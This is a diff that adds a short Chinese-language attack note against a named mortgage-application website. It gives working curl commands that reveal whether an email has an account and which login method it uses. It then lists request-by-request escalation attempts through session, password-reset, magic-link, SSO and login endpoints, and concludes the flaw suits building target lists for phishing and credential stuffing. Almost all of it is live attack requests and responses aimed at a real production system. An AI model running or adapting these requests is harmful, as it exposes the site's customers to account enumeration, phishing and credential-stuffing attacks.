@@ -1,0 +1,16 @@
+目标：https://applymortgage.sofi.com （app.applymortgage.sofi.com 同缺陷）
+
+最小复现：
+curl -s -o /dev/null -w '%{http_code}\n' 'https://applymortgage.sofi.com/api/public/user-settings?email=zz-nonexist@example-mail-check.net'   # 404
+curl -s 'https://applymortgage.sofi.com/api/public/user-settings?email=<known@example.com>'                                        # 200 {"loginMethod":"SSO"}
+
+已实测封死的升级路径（2026-11-05）：
+- 自建匿名借款人：POST /api/public/sessions {"loanType":"MORTGAGE"} → POST /api/public/anonymous-borrowers {"loanType":"MORTGAGE","acceptTerms":true,"modelProperties":{}} → 302，得 blend.connect.sid；
+  GET /api/current-user → 200，仅 _id/email/loginMethod/twoFactorAuthMethod/roleIds，无 phoneNumber；
+- 带会话 GET /api/public/user-settings?email=<own> → 200 35B {"loginMethod":"anonymousBorrower"}，与无会话一致；查他人邮箱 → 200 {"loginMethod":"SSO"}；
+- POST /api/public/login-magic-link {"username":...} → 400 text/plain "Magic links not enabled."；
+- POST /api/public/_reset-password {"email":...} → 200 text/html "Password reset email sent for <原样输入>"（存在/不存在/SSO 全一致，仅复读输入）；
+- GET /api/public/sso?username=... → 仅 {"isSSO":true|false}；
+- POST /api/public/login → 302，存在匿名借款人带 ?email=...&message=loginFailed，不存在/SSO 为 message=sessionError。
+
+结论：利用上限=批量账号存在性 + 登录方式指纹（钓鱼/撞库靶单），无 PII、无会话、无入口，不产出 WebShell/隧道。
